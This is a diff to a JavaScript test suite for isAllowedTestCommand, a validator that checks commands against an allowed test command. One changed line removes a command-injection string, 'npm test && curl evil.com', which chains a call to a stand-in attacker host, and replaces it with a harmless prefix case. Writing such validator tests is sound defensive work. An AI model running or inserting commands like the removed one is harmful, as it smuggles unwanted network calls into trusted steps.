@@ -41,7 +41,7 @@ describe("isAllowedTestCommand", () => {
   });
 
   test("blocks a command that only shares a prefix with the allowed command", () => {
-    expect(isAllowedTestCommand("npm test && curl evil.com", "npm test").allowed).toBe(false);
+    expect(isAllowedTestCommand("npm testing", "npm test").allowed).toBe(false);
   });
 
   test("blocks a command containing shell metacharacters even if it looks similar", () => {
